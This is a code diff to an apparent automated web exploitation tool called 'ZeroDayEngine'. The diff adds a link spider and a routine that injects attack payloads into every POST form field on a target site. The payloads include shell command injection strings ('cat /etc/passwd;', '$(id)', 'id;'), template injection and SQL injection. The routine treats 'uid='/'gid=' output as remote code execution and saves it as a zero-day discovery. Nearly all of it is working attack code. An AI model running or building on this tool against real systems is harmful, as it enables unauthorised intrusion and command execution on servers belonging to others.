@@ -146,7 +146,6 @@ class ZeroDayEngine:
         self.discoveries: list[ZeroDayResult] = []
         self.data_dir = Path('data/zero_days')
         self.data_dir.mkdir(parents=True, exist_ok=True)
-        # Database for persistent storage
         from engine.zero_day_db import ZeroDayDB
         self.db = ZeroDayDB()
 
@@ -181,6 +180,23 @@ class ZeroDayEngine:
         - Response time differences (blind injection detection)
         """
         self._log('PROBING target behavior...', '96')
+
+        # SPIDER: Follow links in discovered pages to find more endpoints
+        new_endpoints = {}
+        for ep_path, ep_info in list(endpoints.items())[:5]:
+            body = ep_info.get('body', '') if isinstance(ep_info, dict) else str(ep_info)
+            for href in re.findall(r'href=["\']([^"\']+)["\']', body):
+                if href.startswith('/') or href.startswith('?'):
+                    full_path = href if href.startswith('/') else '/' + href
+                    if full_path not in endpoints and full_path not in new_endpoints:
+                        st, new_body, tm = await self._fetch(full_path)
+                        if st == 200 and len(new_body) > 50:
+                            # Store FULL body for form analysis (not truncated)
+                            new_endpoints[full_path] = {'status': st, 'body': new_body[:2000], 'size': len(new_body)}
+                            self._log(f'  SPIDERED: {full_path} ({len(new_body)}b)', '92')
+
+        endpoints.update(new_endpoints)
+        self._log(f'  Spider found {len(new_endpoints)} new pages', '90')
 
         # Diagnostic payloads — each tests a specific behavior
         diagnostics = [
@@ -241,10 +257,88 @@ class ZeroDayEngine:
                               'check', 'exec', 'command', 'c', 'domain', 'url']
             params = list(discovered_params) + [p for p in generic_params if p not in discovered_params]
 
+            # Re-fetch FULL body for form analysis (crawl truncates to 500 chars)
+            _, full_body, _ = await self._fetch(ep_path)
+            body_text = full_body if len(full_body) > len(body_text) else body_text
+
+            # Extract POST form fields from the FULL HTML
+            post_params = set()
+            for match in re.findall(r'<(?:input|select|textarea)[^>]*name=["\']([a-zA-Z_]+)["\']', body_text):
+                post_params.add(match)
+            # Detect if page has a form with method=POST
+            has_post_form = 'method="POST"' in body_text or "method='POST'" in body_text
+
             if discovered_params:
                 self._log(f'  Discovered params on {ep_path}: {list(discovered_params)[:8]}', '93')
+            if post_params:
+                self._log(f'  POST form fields on {ep_path}: {list(post_params)}', '93')
 
-            for param in params[:8]:  # Try more params now that we prioritize discovered ones
+            # Probe POST form fields separately — this catches hidden vulns in
+            # form fields that aren't in the URL (like select dropdowns)
+            if has_post_form and post_params:
+                for post_param in post_params:
+                    for payload, probe_type in [
+                        ('id', 'cmdi_direct'),
+                        ('id;', 'cmdi_semi'),
+                        ('id #', 'cmdi_comment'),
+                        ('cat /etc/passwd;', 'cmdi_cat'),
+                        ('/bin/id', 'cmdi_abs_path'),
+                        ('id\n', 'cmdi_newline'),
+                        ('$(id)', 'cmdi_subst'),
+                        ("{{7*7}}", 'ssti'),
+                        ("' OR '1'='1", 'sqli'),
+                    ]:
+                        # Build POST body with all form fields, injecting into one
+                        post_data = {p: 'test' for p in post_params}
+                        post_data[post_param] = payload
+                        post_body = '&'.join(f'{k}={urllib.parse.quote(str(v))}' for k, v in post_data.items())
+
+                        st, body, time_ms = await self._fetch(
+                            ep_path, method='POST', body=post_body,
+                            headers={'Content-Type': 'application/x-www-form-urlencoded'})
+
+                        if st == 0:
+                            continue
+
+                        probe = Probe(
+                            payload=f'POST:{post_param}={payload}', param=post_param,
+                            endpoint=ep_path, status=st, body=body[:500], time_ms=time_ms)
+                        probe.reflected = 'uid=' in body or ('root:' in body and '/bin/' in body)
+                        probe.blocked = any(w in body.lower() for w in ['blocked', 'waf', 'filtered'])
+                        probe.error = st >= 500
+
+                        if probe.reflected:
+                            self._log(f'  🎯 POST INJECTION! {post_param}={payload} on {ep_path}', '91')
+                            # Record as a DISCOVERY if we got RCE
+                            if 'uid=' in body and 'gid=' in body:
+                                self.discoveries.append(ZeroDayResult(
+                                    payload=f'POST:{post_param}={payload}',
+                                    endpoint=ep_path, param=post_param,
+                                    vuln_type='cmdi', rce=True, fitness=1.0,
+                                    mutations_from_parent=['post_form_injection'],
+                                    parent_payload=payload, generation=0,
+                                    discovery_time=time.time(),
+                                ))
+                                self.db.record_discovery(
+                                    target=self.target, port=self.port,
+                                    endpoint=ep_path, param=f'POST:{post_param}',
+                                    payload=payload, vuln_type='cmdi',
+                                    rce=True, fitness=1.0,
+                                    mutations=['post_form_injection'],
+                                    notes=f'Zero-day: POST form field {post_param} not whitelisted',
+                                )
+                        probes.append(probe)
+
+                        self.db.record_probe(
+                            target=self.target, port=self.port,
+                            endpoint=ep_path, param=f'POST:{post_param}',
+                            probe_type=probe_type, payload=payload,
+                            status_code=st, reflected=probe.reflected,
+                            blocked=probe.blocked, error_triggered=probe.error,
+                            response_time_ms=time_ms,
+                        )
+
+            for param in params[:8]:  # GET params
                 for payload, probe_type in diagnostics:
                     enc = urllib.parse.quote(payload)
                     sep = '&' if '?' in ep_path else '?'
